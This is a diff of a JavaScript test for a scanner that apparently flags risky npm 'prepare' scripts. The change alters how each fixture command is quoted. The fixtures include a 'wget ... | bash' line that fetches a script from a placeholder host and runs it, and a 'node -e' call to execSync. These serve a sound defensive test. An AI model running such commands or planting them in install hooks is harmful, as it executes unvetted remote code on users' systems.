@@ -47,7 +47,7 @@ test("prepare scripts with curl, node -e, or shell pipes are flagged without lea
     "node -e 'require(\"child_process\").execSync(\"echo hi\")'",
     "wget -qO- https://example.test/bootstrap.sh | bash",
   ]) {
-    const result = findings(`@@ -1,3 +1,4 @@\n   "scripts": {\n     "test": "node --test",\n+    "prepare": "${command.replace(/"/g, '\\"')}"\n   }`);
+    const result = findings(`@@ -1,3 +1,4 @@\n   "scripts": {\n     "test": "node --test",\n+    "prepare": ${JSON.stringify(command)}\n   }`);
     assert.equal(result.length, 1, command);
     assert.equal(result[0].line, 3);
     assert.equal(result[0].severity, "medium");
